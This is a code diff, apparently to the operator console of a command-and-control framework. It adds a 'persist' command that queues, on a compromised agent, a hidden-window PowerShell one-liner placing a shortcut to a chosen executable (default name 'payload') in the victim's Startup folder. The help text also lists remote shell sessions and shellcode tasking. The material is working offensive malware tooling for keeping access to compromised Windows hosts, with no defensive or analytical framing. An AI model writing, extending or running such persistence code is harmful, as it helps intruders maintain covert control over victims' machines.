@@ -233,6 +233,8 @@ func (c *console) execute(args []string) bool {
 		c.taskCmd(args)
 	case "shell":
 		c.shellCmd(args)
+	case "persist":
+		c.persistCmd(args)
 	case "results":
 		c.resultsCmd(args)
 	case "clearDB":
@@ -269,6 +271,7 @@ func (c *console) printHelp() {
 	b.WriteString(line("help", "show this help"))
 	b.WriteString(line("list", "list all agents"))
 	b.WriteString(line("shell <id>", "interactive shell session (over HTTPS)"))
+	b.WriteString(line("persist <id> <exe_path>", "add .lnk to Startup folder (persistence)"))
 	b.WriteString(line("task <id> shell start|read|stop", "shell lifecycle"))
 	b.WriteString(line("task <id> shell exec <command>", "run a command in the shell"))
 	b.WriteString(line("task <id> shellcode <file>", "queue a shellcode file"))
@@ -489,6 +492,47 @@ func (c *console) shellInput(line string) {
 	c.shellWaiting = true
 	c.shellTail = ""
 	// вывод приходит через события notify.Result
+}
+
+// persistCmd создаёт ярлык (.lnk) в Startup-папке текущего пользователя,
+// указывающий на заданный файл. Выполняется через powershell в шелле агента.
+func (c *console) persistCmd(args []string) {
+	if len(args) < 3 {
+		c.Error("usage: persist <agent_id> <exe_path>")
+		return
+	}
+	agentID, ok := resolveAgentID(args[1])
+	if !ok {
+		c.Error("agent not found: " + args[1])
+		return
+	}
+	exePath := strings.Join(args[2:], " ")
+
+	// имя ярлыка = имя файла без расширения + .lnk
+	name := exePath
+	if idx := strings.LastIndex(name, "\\"); idx >= 0 {
+		name = name[idx+1:]
+	}
+	if idx := strings.LastIndex(name, "."); idx > 0 {
+		name = name[:idx]
+	}
+	if name == "" {
+		name = "payload"
+	}
+	name += ".lnk"
+
+	// powershell-однострочник: создать ярлык в Startup и сохранить
+	ps := fmt.Sprintf(
+		"$l=[Environment]::GetFolderPath('Startup')+'\\%s';$s=(New-Object -ComObject WScript.Shell).CreateShortcut($l);$s.TargetPath='%s';$s.Save()",
+		name, exePath,
+	)
+	full := "powershell -NoProfile -WindowStyle Hidden -Command \"" + ps + "\""
+
+	if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "exec", "data": full}}); err != nil {
+		c.Error("failed to queue task: " + err.Error())
+		return
+	}
+	c.Success("persistence queued for " + shortID(agentID) + " -> " + name)
 }
 
 func (c *console) listenerCmd(args []string) {
